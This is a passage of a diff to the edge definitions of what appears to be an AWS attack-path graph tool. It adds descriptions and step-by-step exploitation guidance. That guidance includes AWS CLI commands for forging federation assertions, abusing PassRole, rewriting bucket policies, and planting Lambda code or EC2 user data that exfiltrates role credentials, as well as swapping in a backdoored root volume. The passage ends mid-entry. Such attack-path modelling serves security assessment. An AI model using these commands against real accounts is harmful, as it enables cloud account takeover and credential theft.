-            "content": "**Original edge:** `{{ .Kind.Name }}`\n\nThis relationship starts at a provider or cluster, so there is no source-principal managed policy attachment to display.\n\n{{ with .Properties.composite_components }}\n**Observed constituent permissions:**\n\n```json\n{{ toPrettyJson (fromJson .) }}\n```\n{{ end }}\n\n{{ $query := printf `MATCH p = (source)-[original:AWS_CanAssumeRoleWithSAML]->(target)\nWHERE id(original) = %v\nRETURN p LIMIT 500` .RelationshipID }}\n{{ $encodedQuery := $query | b64enc | urlquery }}\n[View Composite Graph In New Tab](/ui/explore?exploreSearchTab=cypher&searchType=cypher&cypherSearch={{ $encodedQuery }})"
-          }
-        },
         "description": {
           "title": "Description",
           "position": 2,
           "markdown": {
-            "content": "{{ with .Properties.description }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No description guidance was recorded for this edge.{{ end }}"
+            "content": "The source is a SAML identity provider that the target role trusts for sts:AssumeRoleWithSAML. Anyone able to produce a valid assertion from that provider (e.g. a compromised IdP, or an attacker who can rewrite the provider's signing certificate via AWS_CanUpdateSAMLProvider) can obtain the role directly through federation."
           }
         },
         "exploitation": {
           "title": "Exploitation",
           "position": 3,
           "markdown": {
-            "content": "{{ with .Properties.exploitation }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No exploitation guidance was recorded for this edge.{{ end }}"
+            "content": "1. Produce a SAML assertion the provider will sign/validate for the target role (requires control of, or a valid login to, the trusted IdP).\n\n2. Exchange it for role credentials:\n\n   ```bash\n   aws sts assume-role-with-saml --role-arn <target-role-arn> --principal-arn <saml-provider-arn> --saml-assertion <base64-assertion>\n   ```\n\n3. Export the returned credentials and act as the role."
           }
         }
       }
@@ -1372,25 +1330,18 @@
       "description": "Principal can call sts:AssumeRoleWithWebIdentity to assume a role via OIDC federation",
       "is_traversable": true,
       "info": {
-        "composite_view": {
-          "title": "Composite View",
-          "position": 1,
-          "markdown": {
-            "content": "**Original edge:** `{{ .Kind.Name }}`\n\nThis relationship starts at a provider or cluster, so there is no source-principal managed policy attachment to display.\n\n{{ with .Properties.composite_components }}\n**Observed constituent permissions:**\n\n```json\n{{ toPrettyJson (fromJson .) }}\n```\n{{ end }}\n\n{{ $query := printf `MATCH p = (source)-[original:AWS_CanAssumeRoleWithWebIdentity]->(target)\nWHERE id(original) = %v\nRETURN p LIMIT 500` .RelationshipID }}\n{{ $encodedQuery := $query | b64enc | urlquery }}\n[View Composite Graph In New Tab](/ui/explore?exploreSearchTab=cypher&searchType=cypher&cypherSearch={{ $encodedQuery }})"
-          }
-        },
         "description": {
           "title": "Description",
           "position": 2,
           "markdown": {
-            "content": "{{ with .Properties.description }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No description guidance was recorded for this edge.{{ end }}"
+            "content": "The source is an OIDC identity provider that the target role trusts for sts:AssumeRoleWithWebIdentity. Anyone able to mint a valid token from that provider for the subject/audience the role's trust expects (e.g. a compromised issuer, or an attacker who can rewrite the provider's thumbprint via AWS_CanUpdateOIDCProviderThumbprint) can obtain the role directly through federation."
           }
         },
         "exploitation": {
           "title": "Exploitation",
           "position": 3,
           "markdown": {
-            "content": "{{ with .Properties.exploitation }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No exploitation guidance was recorded for this edge.{{ end }}"
+            "content": "1. Obtain or mint an OIDC token from the trusted provider matching the sub/aud condition in the role's trust policy.\n\n2. Exchange it for role credentials:\n\n   ```bash\n   aws sts assume-role-with-web-identity --role-arn <target-role-arn> --role-session-name s --web-identity-token <jwt>\n   ```\n\n3. Export the returned credentials and act as the role."
           }
         }
       }
@@ -1410,25 +1361,18 @@
       "description": "Principal can call iam:UpdateSAMLProvider to update the metadata of a SAML provider",
       "is_traversable": true,
       "info": {
-        "composite_view": {
-          "title": "Composite View",
-          "position": 1,
-          "markdown": {
-            "content": "**Original edge:** `{{ .Kind.Name }}`\n\n{{ with .Properties.allow_sources }}\n**Recorded policy sources:** {{ . }}\n{{ end }}\n\n{{ with .Properties.composite_components }}\n**Observed constituent permissions:**\n\n```json\n{{ toPrettyJson (fromJson .) }}\n```\n{{ end }}\n\n{{ $query := printf `MATCH p = (source)-[original:AWS_CanUpdateSAMLProvider]->(target)\nWHERE id(original) = %v\nRETURN p LIMIT 500` .RelationshipID }}\n{{ $encodedQuery := $query | b64enc | urlquery }}\n[View Composite Graph In New Tab](/ui/explore?exploreSearchTab=cypher&searchType=cypher&cypherSearch={{ $encodedQuery }})\n\n{{ with .Properties.allow_sources }}\n{{ $sources := . | replace \"\\\\\" \"\\\\\\\\\" | replace \"'\" \"\\\\'\" }}\n{{ $policyQuery := printf `MATCH p = (source)-[:AWS_MemberOf|AWS_HasPolicy*1..2]->(policy:AWS_Policy)\nWHERE id(source) = %v AND (', ' + '%s') CONTAINS (', ' + policy.policy_name + '/')\nRETURN p LIMIT 500` $.Source.NodeID $sources }}\n{{ $encodedPolicyQuery := $policyQuery | b64enc | urlquery }}\n[View Recorded Policy Attachments In New Tab](/ui/explore?exploreSearchTab=cypher&searchType=cypher&cypherSearch={{ $encodedPolicyQuery }})\n{{ end }}"
-          }
-        },
         "description": {
           "title": "Description",
           "position": 2,
           "markdown": {
-            "content": "{{ with .Properties.description }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No description guidance was recorded for this edge.{{ end }}"
+            "content": "The source can call iam:UpdateSAMLProvider on the target SAML provider, replacing its metadata (including the signing certificate). By swapping in a certificate it controls, the attacker can forge assertions the provider will validate, and any role that trusts this provider for sts:AssumeRoleWithSAML becomes reachable. The provider is modeled as a usable foothold for this reason."
           }
         },
         "exploitation": {
           "title": "Exploitation",
           "position": 3,
           "markdown": {
-            "content": "{{ with .Properties.exploitation }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No exploitation guidance was recorded for this edge.{{ end }}"
+            "content": "1. Build a SAML metadata document containing a signing certificate whose private key you control.\n\n2. Overwrite the provider's metadata:\n\n   ```bash\n   aws --profile <attacker-profile> iam update-saml-provider --saml-provider-arn <saml-provider-arn> --saml-metadata-document file://<evil-metadata.xml>\n   ```\n\n3. Identify a role that trusts this provider (its trust policy names the provider ARN) and forge a signed assertion for it.\n\n4. Assume that role:\n\n   ```bash\n   aws sts assume-role-with-saml --role-arn <target-role-arn> --principal-arn <saml-provider-arn> --saml-assertion <base64-assertion>\n   ```"
           }
         }
       }
@@ -1448,25 +1392,18 @@
       "description": "Principal can call iam:UpdateOpenIDConnectProviderThumbprint to update an OIDC provider's thumbprint",
       "is_traversable": true,
       "info": {
-        "composite_view": {
-          "title": "Composite View",
-          "position": 1,
-          "markdown": {
-            "content": "**Original edge:** `{{ .Kind.Name }}`\n\n{{ with .Properties.allow_sources }}\n**Recorded policy sources:** {{ . }}\n{{ end }}\n\n{{ with .Properties.composite_components }}\n**Observed constituent permissions:**\n\n```json\n{{ toPrettyJson (fromJson .) }}\n```\n{{ end }}\n\n{{ $query := printf `MATCH p = (source)-[original:AWS_CanUpdateOIDCProviderThumbprint]->(target)\nWHERE id(original) = %v\nRETURN p LIMIT 500` .RelationshipID }}\n{{ $encodedQuery := $query | b64enc | urlquery }}\n[View Composite Graph In New Tab](/ui/explore?exploreSearchTab=cypher&searchType=cypher&cypherSearch={{ $encodedQuery }})\n\n{{ with .Properties.allow_sources }}\n{{ $sources := . | replace \"\\\\\" \"\\\\\\\\\" | replace \"'\" \"\\\\'\" }}\n{{ $policyQuery := printf `MATCH p = (source)-[:AWS_MemberOf|AWS_HasPolicy*1..2]->(policy:AWS_Policy)\nWHERE id(source) = %v AND (', ' + '%s') CONTAINS (', ' + policy.policy_name + '/')\nRETURN p LIMIT 500` $.Source.NodeID $sources }}\n{{ $encodedPolicyQuery := $policyQuery | b64enc | urlquery }}\n[View Recorded Policy Attachments In New Tab](/ui/explore?exploreSearchTab=cypher&searchType=cypher&cypherSearch={{ $encodedPolicyQuery }})\n{{ end }}"
-          }
-        },
         "description": {
           "title": "Description",
           "position": 2,
           "markdown": {
-            "content": "{{ with .Properties.description }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No description guidance was recorded for this edge.{{ end }}"
+            "content": "The source can call iam:UpdateOpenIDConnectProviderThumbprint on the target OIDC provider, changing the TLS thumbprint AWS uses to validate the issuer. By pointing the thumbprint at infrastructure it controls, the attacker can have AWS accept tokens it signs, making any role that trusts this provider for sts:AssumeRoleWithWebIdentity reachable. The provider is modeled as a usable foothold for this reason."
           }
         },
         "exploitation": {
           "title": "Exploitation",
           "position": 3,
           "markdown": {
-            "content": "{{ with .Properties.exploitation }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No exploitation guidance was recorded for this edge.{{ end }}"
+            "content": "1. Stand up an issuer endpoint you control whose TLS certificate chain you can present, and compute its thumbprint.\n\n2. Update the provider's thumbprint to match your endpoint:\n\n   ```bash\n   aws --profile <attacker-profile> iam update-open-id-connect-provider-thumbprint --open-id-connect-provider-arn <oidc-provider-arn> --thumbprint-list <your-thumbprint>\n   ```\n\n3. Mint a JWT signed by your issuer with the sub/aud a target role's trust expects, then assume that role:\n\n   ```bash\n   aws sts assume-role-with-web-identity --role-arn <target-role-arn> --role-session-name s --web-identity-token <your-jwt>\n   ```"
           }
         }
       }
@@ -1517,14 +1454,14 @@
           "title": "Description",
           "position": 2,
           "markdown": {
-            "content": "{{ with .Properties.description }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No description guidance was recorded for this edge.{{ end }}"
+            "content": "Merged PassRole escalation. The source can iam:PassRole the target role to an AWS service (EC2, Lambda, CloudFormation, SSM, or EKS) and stand up a workload that runs as it, thereby obtaining the role's credentials. The `services` property lists services the role already trusts (a direct pass); `services_via_trust_rewrite` lists services reachable only after first rewriting the role's trust via iam:UpdateAssumeRolePolicy; `methods` records which paths produced the edge. Consolidates the per-service AWS_CanPassRoleVia* constituents below."
           }
         },
         "exploitation": {
           "title": "Exploitation",
           "position": 3,
           "markdown": {
-            "content": "{{ with .Properties.exploitation }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No exploitation guidance was recorded for this edge.{{ end }}"
+            "content": "Worked example via EC2 (consult `services`/`methods` for the paths that apply to this edge):\n\n1. Launch an instance with the target role as its instance profile:\n\n   ```bash\n   aws --profile <attacker-profile> ec2 run-instances --image-id <ami> --instance-type t3.micro --iam-instance-profile Arn=<instance-profile-arn-for-role> --user-data file://exfil.sh\n   ```\n\n2. From the instance (via user-data, SSM, or SSH) read the role's credentials from IMDS and use them.\n   Alternatively pass via Lambda (`lambda create-function --role <target-role-arn>` then invoke and read its env), or via CloudFormation CreateStack with a resource that assumes the role. If the role does not yet trust the service, first iam:update-assume-role-policy to add the service principal (see services_via_trust_rewrite)."
           }
         }
       }
@@ -1650,14 +1587,14 @@
           "title": "Description",
           "position": 2,
           "markdown": {
-            "content": "{{ with .Properties.description }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No description guidance was recorded for this edge.{{ end }}"
+            "content": "Meta edge collapsing full control of an S3 bucket \u2014 the access-policy controls (PutBucketPolicy, PutBucketAcl, PutBucketOwnershipControls, PutBucketPublicAccessBlock) plus the read/write/delete primitives. A principal who can rewrite the bucket policy and ACLs can grant itself any access to the bucket and its objects, so full bucket control is modeled as a pivot into the bucket and its contents."
           }
         },
         "exploitation": {
           "title": "Exploitation",
           "position": 3,
           "markdown": {
-            "content": "{{ with .Properties.exploitation }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No exploitation guidance was recorded for this edge.{{ end }}"
+            "content": "1. Rewrite the bucket policy to grant your principal full access:\n\n   ```bash\n   aws --profile <attacker-profile> s3api put-bucket-policy --bucket <bucket> --policy '{\"Version\":\"2012-10-17\",\"Statement\":[{\"Effect\":\"Allow\",\"Principal\":{\"AWS\":\"<attacker-principal-arn>\"},\"Action\":\"s3:*\",\"Resource\":[\"arn:aws:s3:::<bucket>\",\"arn:aws:s3:::<bucket>/*\"]}]}'\n   ```\n\n2. Read, overwrite, or delete any object:\n\n   ```bash\n   aws --profile <attacker-profile> s3 ls s3://<bucket>/\n   aws --profile <attacker-profile> s3 cp s3://<bucket>/<key> .\n   ```\n\n3. If objects are consumed by other workloads (e.g. code/config buckets), overwriting them can pivot further."
           }
         }
       }
@@ -1737,25 +1674,18 @@
       "description": "IAM user or role can read an SSM parameter value via ssm:GetParameter, subject to recorded conditions and SecureString decryption prerequisites",
       "is_traversable": true,
       "info": {
-        "composite_view": {
-          "title": "Composite View",
-          "position": 1,
-          "markdown": {
-            "content": "**Original edge:** `{{ .Kind.Name }}`\n\n**Source:** `{{ .Source.Properties.name | default \"Unknown principal\" }}`\n\n**Destination:** `{{ .Target.Properties.name | default \"Unknown parameter\" }}`\n\n{{ with .Properties.allow_sources }}\n**Recorded identity-policy sources:** {{ . }}\n{{ else }}\nNo managed identity-policy source was recorded for this edge. This does not mean no policy contributed.\n{{ end }}\n\n{{ with .Properties.composite_components }}\n**Required SSM read and key decryption permissions:**\n\n```json\n{{ . | fromJson | toPrettyJson }}\n```\n{{ end }}\n\nPlain String/StringList reads use the direct edge. SecureString reads require a resolved key, a usable key state (Enabled or Updating), and effective same-principal kms:Decrypt in the SSM forwarding context; the recorded components identify both permissions. The default AWS-managed key grants Decrypt without a separate identity Allow, but effective denies still restrict it. Missing key inventory or authorization suppresses the read. Unknown authorization conditions remain requirements. This is terminal value access; no additional credential relationship is implied.\n\n{{ $query := printf `MATCH p = (source)-[original:AWS_CanGetSSMParameter]->(target)\nWHERE id(original) = %v\nRETURN p LIMIT 500` .RelationshipID }}\n{{ $encodedQuery := $query | b64enc | urlquery }}\n[View Composite Graph In New Tab](/ui/explore?exploreSearchTab=cypher&searchType=cypher&cypherSearch={{ $encodedQuery }})"
-          }
-        },
         "description": {
           "title": "Description",
           "position": 2,
           "markdown": {
-            "content": "{{ with .Properties.description }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No description guidance was recorded for this edge.{{ end }}"
+            "content": "The source IAM user or role can read the target same-account SSM parameter value with ssm:GetParameter. SecureString reads require a resolved key in Enabled or Updating state and effective same-principal kms:Decrypt in the SSM forwarding context. The default key policy grants Decrypt without a separate identity Allow; effective denies still restrict access. Missing key inventory or authorization suppresses the read. Recorded unknown conditions remain authorization requirements. Missing parameter Type or SecureString KeyId suppresses this read edge. Terminal value access does not imply further credential access."
           }
         },
         "exploitation": {
           "title": "Exploitation",
           "position": 3,
           "markdown": {
-            "content": "{{ with .Properties.exploitation }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No exploitation guidance was recorded for this edge.{{ end }}"
+            "content": "Use the source identity to request the target parameter with ssm:GetParameter. For SecureString, request decryption and satisfy the recorded SSM and KMS conditions. Composite components identify ssm:GetParameter on the parameter and kms:Decrypt on the resolved key. GetParameters, GetParametersByPath, ParameterHistory and cross-account parameter sharing are outside this edge. The collector retains metadata only and does not retrieve parameter values."
           }
         }
       }
@@ -1800,25 +1730,18 @@
       "description": "Principal can call lambda:UpdateFunctionCode to replace the code of a Lambda function",
       "is_traversable": true,
       "info": {
-        "composite_view": {
-          "title": "Composite View",
-          "position": 1,
-          "markdown": {
-            "content": "**Original edge:** `{{ .Kind.Name }}`\n\n{{ with .Properties.allow_sources }}\n**Recorded policy sources:** {{ . }}\n{{ end }}\n\n{{ with .Properties.composite_components }}\n**Observed constituent permissions:**\n\n```json\n{{ toPrettyJson (fromJson .) }}\n```\n{{ end }}\n\n{{ $query := printf `MATCH p = (source)-[original:AWS_CanUpdateLambdaCode]->(target)\nWHERE id(original) = %v\nRETURN p LIMIT 500` .RelationshipID }}\n{{ $encodedQuery := $query | b64enc | urlquery }}\n[View Composite Graph In New Tab](/ui/explore?exploreSearchTab=cypher&searchType=cypher&cypherSearch={{ $encodedQuery }})\n\n{{ with .Properties.allow_sources }}\n{{ $sources := . | replace \"\\\\\" \"\\\\\\\\\" | replace \"'\" \"\\\\'\" }}\n{{ $policyQuery := printf `MATCH p = (source)-[:AWS_MemberOf|AWS_HasPolicy*1..2]->(policy:AWS_Policy)\nWHERE id(source) = %v AND (', ' + '%s') CONTAINS (', ' + policy.policy_name + '/')\nRETURN p LIMIT 500` $.Source.NodeID $sources }}\n{{ $encodedPolicyQuery := $policyQuery | b64enc | urlquery }}\n[View Recorded Policy Attachments In New Tab](/ui/explore?exploreSearchTab=cypher&searchType=cypher&cypherSearch={{ $encodedPolicyQuery }})\n{{ end }}"
-          }
-        },
         "description": {
           "title": "Description",
           "position": 2,
           "markdown": {
-            "content": "{{ with .Properties.description }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No description guidance was recorded for this edge.{{ end }}"
+            "content": "The source can call lambda:UpdateFunctionCode on the target function, replacing its deployment package with arbitrary code. The next invocation runs the attacker's code as the function's execution role, so the path continues into that role through AWS_RunsAs."
           }
         },
         "exploitation": {
           "title": "Exploitation",
           "position": 3,
           "markdown": {
-            "content": "{{ with .Properties.exploitation }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No exploitation guidance was recorded for this edge.{{ end }}"
+            "content": "1. Build a malicious deployment package that exfiltrates the role credentials from its environment:\n\n   ```bash\n   echo 'def h(e,c):\n    import os;return {k:v for k,v in os.environ.items() if \"AWS_\" in k}' > i.py && zip f.zip i.py\n   ```\n\n2. Replace the function code:\n\n   ```bash\n   aws --profile <attacker-profile> lambda update-function-code --function-name <function-name> --zip-file fileb://f.zip\n   ```\n\n3. Trigger it (or wait for its normal trigger) and read the output:\n\n   ```bash\n   aws --profile <attacker-profile> lambda invoke --function-name <function-name> out.json && cat out.json\n   ```\n\n4. Use the leaked AWS_SESSION_TOKEN credentials to act as the execution role."
           }
         }
       }
@@ -1828,25 +1751,18 @@
       "description": "Principal can call lambda:UpdateFunctionConfiguration to modify a Lambda function's runtime settings (environment, role, layers, etc.)",
       "is_traversable": true,
       "info": {
-        "composite_view": {
-          "title": "Composite View",
-          "position": 1,
-          "markdown": {
-            "content": "**Original edge:** `{{ .Kind.Name }}`\n\n{{ with .Properties.allow_sources }}\n**Recorded policy sources:** {{ . }}\n{{ end }}\n\n{{ with .Properties.composite_components }}\n**Observed constituent permissions:**\n\n```json\n{{ toPrettyJson (fromJson .) }}\n```\n{{ end }}\n\n{{ $query := printf `MATCH p = (source)-[original:AWS_CanUpdateLambdaConfiguration]->(target)\nWHERE id(original) = %v\nRETURN p LIMIT 500` .RelationshipID }}\n{{ $encodedQuery := $query | b64enc | urlquery }}\n[View Composite Graph In New Tab](/ui/explore?exploreSearchTab=cypher&searchType=cypher&cypherSearch={{ $encodedQuery }})\n\n{{ with .Properties.allow_sources }}\n{{ $sources := . | replace \"\\\\\" \"\\\\\\\\\" | replace \"'\" \"\\\\'\" }}\n{{ $policyQuery := printf `MATCH p = (source)-[:AWS_MemberOf|AWS_HasPolicy*1..2]->(policy:AWS_Policy)\nWHERE id(source) = %v AND (', ' + '%s') CONTAINS (', ' + policy.policy_name + '/')\nRETURN p LIMIT 500` $.Source.NodeID $sources }}\n{{ $encodedPolicyQuery := $policyQuery | b64enc | urlquery }}\n[View Recorded Policy Attachments In New Tab](/ui/explore?exploreSearchTab=cypher&searchType=cypher&cypherSearch={{ $encodedPolicyQuery }})\n{{ end }}"
-          }
-        },
         "description": {
           "title": "Description",
           "position": 2,
           "markdown": {
-            "content": "{{ with .Properties.description }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No description guidance was recorded for this edge.{{ end }}"
+            "content": "The source can call lambda:UpdateFunctionConfiguration on the target function. Configuration changes can subvert execution \u2014 altering environment variables, handler, layers, or even the execution role \u2014 so the function is treated as compromised and the path continues into its execution role through AWS_RunsAs."
           }
         },
         "exploitation": {
           "title": "Exploitation",
           "position": 3,
           "markdown": {
-            "content": "{{ with .Properties.exploitation }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No exploitation guidance was recorded for this edge.{{ end }}"
+            "content": "1. Identify a layer or handler you can influence, or change the function's environment to redirect its behaviour. For example, point the handler at attacker-supplied code shipped via a layer:\n\n   ```bash\n   aws --profile <attacker-profile> lambda update-function-configuration --function-name <function-name> --layers <attacker-layer-arn> --handler evil.h\n   ```\n\n2. Invoke the function so the new configuration executes as the execution role:\n\n   ```bash\n   aws --profile <attacker-profile> lambda invoke --function-name <function-name> out.json\n   ```\n\n3. Capture the execution role's credentials from your injected code and act as the role."
           }
         }
       }
@@ -1877,14 +1793,14 @@
           "title": "Description",
           "position": 2,
           "markdown": {
-            "content": "{{ with .Properties.description }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No description guidance was recorded for this edge.{{ end }}"
+            "content": "Meta edge collapsing the Lambda primitives that let a principal take over a function's execution (update its code or configuration, invoke it). It remains traversable because it subsumes the already-traversable function-compromise edges, and the path continues into the function's execution role through AWS_RunsAs."
           }
         },
         "exploitation": {
           "title": "Exploitation",
           "position": 3,
           "markdown": {
-            "content": "{{ with .Properties.exploitation }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No exploitation guidance was recorded for this edge.{{ end }}"
+            "content": "1. Use the strongest constituent you hold. Typically lambda:UpdateFunctionCode to replace the package (see AWS_CanUpdateLambdaCode), then invoke:\n\n   ```bash\n   aws --profile <attacker-profile> lambda update-function-code --function-name <function-name> --zip-file fileb://f.zip\n   aws --profile <attacker-profile> lambda invoke --function-name <function-name> out.json\n   ```\n\n2. Recover the execution role's credentials from the run and act as the role."
           }
         }
       }
@@ -1905,14 +1821,14 @@
           "title": "Description",
           "position": 2,
           "markdown": {
-            "content": "{{ with .Properties.description }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No description guidance was recorded for this edge.{{ end }}"
+            "content": "Meta edge collapsing full control of a Lambda function (the write primitives plus permission/event-source/URL/delete controls). It remains traversable because it subsumes the already-traversable function-compromise edges; the path continues into the function's execution role through AWS_RunsAs."
           }
         },
         "exploitation": {
           "title": "Exploitation",
           "position": 3,
           "markdown": {
-            "content": "{{ with .Properties.exploitation }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No exploitation guidance was recorded for this edge.{{ end }}"
+            "content": "1. With full control of the function, replace its code and invoke it (see AWS_CanUpdateLambdaCode):\n\n   ```bash\n   aws --profile <attacker-profile> lambda update-function-code --function-name <function-name> --zip-file fileb://f.zip\n   aws --profile <attacker-profile> lambda invoke --function-name <function-name> out.json\n   ```\n\n2. You may also add a public function URL / resource policy (add-permission) for a durable trigger. Recover the execution role credentials from the run and act as the role."
           }
         }
       }
@@ -1922,25 +1838,18 @@
       "description": "Principal can call ec2:ModifyInstanceAttribute to modify EC2 instance attributes such as user data for code execution",
       "is_traversable": true,
       "info": {
-        "composite_view": {
-          "title": "Composite View",
-          "position": 1,
-          "markdown": {
-            "content": "**Original edge:** `{{ .Kind.Name }}`\n\n{{ with .Properties.allow_sources }}\n**Recorded policy sources:** {{ . }}\n{{ end }}\n\n{{ with .Properties.composite_components }}\n**Observed constituent permissions:**\n\n```json\n{{ toPrettyJson (fromJson .) }}\n```\n{{ end }}\n\n{{ $query := printf `MATCH p = (source)-[original:AWS_CanModifyEC2InstanceAttribute]->(target)\nWHERE id(original) = %v\nRETURN p LIMIT 500` .RelationshipID }}\n{{ $encodedQuery := $query | b64enc | urlquery }}\n[View Composite Graph In New Tab](/ui/explore?exploreSearchTab=cypher&searchType=cypher&cypherSearch={{ $encodedQuery }})\n\n{{ with .Properties.allow_sources }}\n{{ $sources := . | replace \"\\\\\" \"\\\\\\\\\" | replace \"'\" \"\\\\'\" }}\n{{ $policyQuery := printf `MATCH p = (source)-[:AWS_MemberOf|AWS_HasPolicy*1..2]->(policy:AWS_Policy)\nWHERE id(source) = %v AND (', ' + '%s') CONTAINS (', ' + policy.policy_name + '/')\nRETURN p LIMIT 500` $.Source.NodeID $sources }}\n{{ $encodedPolicyQuery := $policyQuery | b64enc | urlquery }}\n[View Recorded Policy Attachments In New Tab](/ui/explore?exploreSearchTab=cypher&searchType=cypher&cypherSearch={{ $encodedPolicyQuery }})\n{{ end }}"
-          }
-        },
         "description": {
           "title": "Description",
           "position": 2,
           "markdown": {
-            "content": "{{ with .Properties.description }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No description guidance was recorded for this edge.{{ end }}"
+            "content": "The source can call ec2:ModifyInstanceAttribute on the target instance, which can rewrite its userData. Replacement userData runs as root on the next boot, giving code execution on the instance, so the path continues into the instance profile role through AWS_RunsAs."
           }
         },
         "exploitation": {
           "title": "Exploitation",
           "position": 3,
           "markdown": {
-            "content": "{{ with .Properties.exploitation }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No exploitation guidance was recorded for this edge.{{ end }}"
+            "content": "1. Stop the instance (userData can only be modified while stopped):\n\n   ```bash\n   aws --profile <attacker-profile> ec2 stop-instances --instance-ids <instance-id>\n   ```\n\n2. Overwrite its userData with a script that runs your payload on boot (base64-encoded), e.g. one that reads IMDS and exfiltrates the role credentials:\n\n   ```bash\n   aws --profile <attacker-profile> ec2 modify-instance-attribute --instance-id <instance-id> --user-data Value=$(base64 -w0 boot.sh)\n   ```\n\n3. Start the instance:\n\n   ```bash\n   aws --profile <attacker-profile> ec2 start-instances --instance-ids <instance-id>\n   ```\n\n4. Your script runs as root on boot; collect the instance profile role's credentials and act as the role."
           }
         }
       }
@@ -1976,14 +1885,14 @@
           "title": "Description",
           "position": 2,
           "markdown": {
-            "content": "{{ with .Properties.description }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No description guidance was recorded for this edge.{{ end }}"
+            "content": "Composite instance-compromise edge. The source holds ec2:StopInstances, DetachVolume, AttachVolume, and StartInstances on an EBS-root instance. By stopping the instance, detaching its root volume, attaching a volume it controls (or modifying the detached one), and restarting, the attacker gains code execution as the instance profile role \u2014 so the path continues through AWS_RunsAs. Computed from the four raw permissions, so it has no pre-existing constituent graph edges."
           }
         },
         "exploitation": {
           "title": "Exploitation",
           "position": 3,
           "markdown": {
-            "content": "{{ with .Properties.exploitation }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No exploitation guidance was recorded for this edge.{{ end }}"
+            "content": "1. Stop the target instance:\n\n   ```bash\n   aws --profile <attacker-profile> ec2 stop-instances --instance-ids <instance-id>\n   ```\n\n2. Detach its root volume:\n\n   ```bash\n   aws --profile <attacker-profile> ec2 detach-volume --volume-id <root-volume-id>\n   ```\n\n3. Attach a volume you control (e.g. one built from your own AMI, with a backdoor / your SSH key baked in) at the root device name:\n\n   ```bash\n   aws --profile <attacker-profile> ec2 attach-volume --instance-id <instance-id> --volume-id <attacker-volume-id> --device /dev/xvda\n   ```\n\n4. Start the instance and access it (SSH/SSM); from there read the instance profile role's credentials from IMDS. The detached original volume can also be mounted elsewhere to read its data."
           }
         }
       }
@@ -2023,25 +1932,18 @@
       "description": "Principal can call ssm:SendCommand to execute commands on SSM-managed EC2 instances",
       "is_traversable": true,
       "info": {
-        "composite_view": {
-          "title": "Composite View",
-          "position": 1,
-          "markdown": {
-            "content": "**Original edge:** `{{ .Kind.Name }}`\n\n{{ with .Properties.allow_sources }}\n**Recorded policy sources:** {{ . }}\n{{ end }}\n\n{{ with .Properties.composite_components }}\n**Observed constituent permissions:**\n\n```json\n{{ toPrettyJson (fromJson .) }}\n```\n{{ end }}\n\n{{ $query := printf `MATCH p = (source)-[original:AWS_SSMCanSendCommand]->(target)\nWHERE id(original) = %v\nRETURN p LIMIT 500` .RelationshipID }}\n{{ $encodedQuery := $query | b64enc | urlquery }}\n[View Composite Graph In New Tab](/ui/explore?exploreSearchTab=cypher&searchType=cypher&cypherSearch={{ $encodedQuery }})\n\n{{ with .Properties.allow_sources }}\n{{ $sources := . | replace \"\\\\\" \"\\\\\\\\\" | replace \"'\" \"\\\\'\" }}\n{{ $policyQuery := printf `MATCH p = (source)-[:AWS_MemberOf|AWS_HasPolicy*1..2]->(policy:AWS_Policy)\nWHERE id(source) = %v AND (', ' + '%s') CONTAINS (', ' + policy.policy_name + '/')\nRETURN p LIMIT 500` $.Source.NodeID $sources }}\n{{ $encodedPolicyQuery := $policyQuery | b64enc | urlquery }}\n[View Recorded Policy Attachments In New Tab](/ui/explore?exploreSearchTab=cypher&searchType=cypher&cypherSearch={{ $encodedPolicyQuery }})\n{{ end }}"
-          }
-        },
         "description": {
           "title": "Description",
           "position": 2,
           "markdown": {
-            "content": "{{ with .Properties.description }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No description guidance was recorded for this edge.{{ end }}"
+            "content": "The source can call ssm:SendCommand against the target managed instance, which is remote code execution: SSM runs the supplied command (e.g. AWS-RunShellScript) as root/SYSTEM on the instance. The path continues into the instance profile role through AWS_RunsAs."
           }
         },
         "exploitation": {
           "title": "Exploitation",
           "position": 3,
           "markdown": {
